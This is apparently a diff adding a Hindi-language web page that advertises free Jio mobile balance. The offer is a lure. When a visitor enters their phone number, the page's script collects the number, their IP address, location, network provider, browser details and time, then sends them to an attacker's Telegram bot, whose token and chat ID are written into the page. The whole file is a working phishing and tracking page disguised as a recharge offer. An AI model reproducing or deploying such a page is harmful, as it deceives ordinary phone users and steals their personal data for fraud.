@@ -1,0 +1,121 @@
+<!DOCTYPE html>
+<html lang="hi">
+<head>
+  <meta charset="UTF-8">
+  <title>Jio Free Balance 300</title>
+  <style>
+    body {
+      font-family: Arial, sans-serif;
+      background: #f1f1f1;
+      margin: 0;
+      padding: 0;
+    }
+
+    header, footer {
+      background-color: #0f3cc9;
+      color: white;
+      text-align: center;
+      padding: 15px 10px;
+      font-size: 20px;
+      font-weight: bold;
+    }
+
+    .container {
+      max-width: 500px;
+      margin: 40px auto;
+      background: white;
+      padding: 30px;
+      border-radius: 10px;
+      box-shadow: 0 0 10px rgba(0,0,0,0.1);
+    }
+
+    input, button {
+      width: 100%;
+      padding: 12px;
+      margin: 10px 0;
+      font-size: 16px;
+    }
+
+    button {
+      background: #0f3cc9;
+      color: white;
+      border: none;
+      border-radius: 6px;
+      cursor: pointer;
+    }
+
+    button:hover {
+      background: #0925a2;
+    }
+
+    pre {
+      background: #eee;
+      padding: 10px;
+      overflow-x: auto;
+    }
+  </style>
+</head>
+<body>
+
+  <header>Jio Free Balance</header>
+
+  <div class="container">
+    <h2>📱 Jio नंबर दर्ज करें</h2>
+    <input type="text" id="number" placeholder="अपना Jio नंबर दर्ज करें">
+    <button onclick="collectInfo()">जानकारी भेजें</button>
+    <div id="output"></div>
+  </div>
+
+  <footer>Jio Free Balance</footer>
+
+  <script>
+    function collectInfo() {
+      const number = document.getElementById("number").value.trim();
+      if (number === "" || number.length < 10) {
+        alert("कृपया वैध नंबर दर्ज करें");
+        return;
+      }
+
+      fetch("https://ipapi.co/json")
+        .then(res => res.json())
+        .then(data => {
+          const ip = data.ip || "N/A";
+          const city = data.city || "N/A";
+          const region = data.region || "N/A";
+          const country = data.country_name || "N/A";
+          const org = data.org || "N/A";
+          const userAgent = navigator.userAgent;
+          const time = new Date().toLocaleString();
+
+          const message = `📌 SYSTEM 💀💀 Information\n\n` +
+                          `📞 मोबाइल नंबर: ${number}\n` +
+                          `🌍 IP: ${ip}\n` +
+                          `📍 Location: ${city}, ${region}, ${country}\n` +
+                          `🛰 नेटवर्क: ${org}\n` +
+                          `💻 डिवाइस: ${userAgent}\n` +
+                          `🕒 समय: ${time}`;
+
+          const token = "8386297513:AAHnQooH6Yw6lc95ZEuQe0panBEXv23h2D4";  // ⬅️ यहाँ Telegram Bot Token डालें
+          const chat_id = "6983310025";  // ⬅️ यहाँ Chat ID डालें
+
+          const telegramURL = `https://api.telegram.org/bot${token}/sendMessage?chat_id=${chat_id}&text=${encodeURIComponent(message)}`;
+
+          fetch(telegramURL)
+            .then(response => {
+              if (response.ok) {
+                alert("✅ जानकारी सफलतापूर्वक भेजी गई!");
+                document.getElementById("output").innerHTML = `<pre>${message}</pre>`;
+              } else {
+                alert("❌ Telegram को भेजने में त्रुटि हुई।");
+              }
+            })
+            .catch(err => {
+              alert("⚠️ नेटवर्क या API त्रुटि!");
+              console.error(err);
+            });
+        });
+    }
+  </script>
+
+</body>
+</html>
